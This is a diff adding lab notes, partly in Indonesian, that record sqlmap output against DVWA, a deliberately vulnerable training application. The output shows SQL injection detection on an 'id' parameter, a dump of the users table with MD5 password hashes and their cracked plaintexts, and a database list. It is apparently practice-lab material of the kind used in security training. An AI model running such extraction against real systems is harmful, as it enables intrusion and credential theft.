@@ -1,0 +1,35 @@
+### Langkah 5.3 - deteksi (ringkasan)
+it looks like the back-end DBMS is 'MySQL'. Do you want to skip test payloads specific for other DBMSes? [Y/n] Y
+Parameter: id (GET)
+    Type: boolean-based blind
+    Type: error-based
+    Type: time-based blind
+    Type: UNION query
+[01:19:39] [INFO] the back-end DBMS is MySQL
+back-end DBMS: MySQL >= 5.1 (MariaDB fork)
+
+
+### Langkah 5.6 - dump users
+Database: dvwa
+Table: users
+[5 entries]
++---------+---------+-----------------------------+---------------------------------------------+-----------+------------+---------------------+--------------+
+| user_id | user    | avatar                      | password                                    | last_name | first_name | last_login          | failed_login |
++---------+---------+-----------------------------+---------------------------------------------+-----------+------------+---------------------+--------------+
+| 1       | admin   | /hackable/users/admin.jpg   | 5f4dcc3b5aa765d61d8327deb882cf99 (password) | admin     | admin      | 2026-12-09 01:10:37 | 0            |
+| 2       | gordonb | /hackable/users/gordonb.jpg | e99a18c428cb38d5f260853678922e03 (abc123)   | Brown     | Gordon     | 2026-12-09 01:10:37 | 0            |
+| 3       | 1337    | /hackable/users/1337.jpg    | 8d3533d75ae2c3966d7e0d4fcc69216b (charley)  | Me        | Hack       | 2026-12-09 01:10:37 | 0            |
+| 4       | pablo   | /hackable/users/pablo.jpg   | 0d107d09f5bbe40cade3de5c71e9e9b7 (letmein)  | Picasso   | Pablo      | 2026-12-09 01:10:37 | 0            |
+| 5       | smithy  | /hackable/users/smithy.jpg  | 5f4dcc3b5aa765d61d8327deb882cf99 (password) | Smith     | Bob        | 2026-12-09 01:10:37 | 0            |
++---------+---------+-----------------------------+---------------------------------------------+-----------+------------+---------------------+--------------+
+
+[01:18:45] [INFO] table 'dvwa.users' dumped to CSV file '/root/.local/share/sqlmap/output/dvwa-target/dump/dvwa/users.csv'
+
+### Lab C - technique B, dbs
+available databases [2]:
+[*] dvwa
+[*] information_schema
+
+[01:18:46] [INFO] fetched data logged to text files under '/root/.local/share/sqlmap/output/dvwa-target'
+
+[*] ending @ 01:18:46 /2026-12-09/
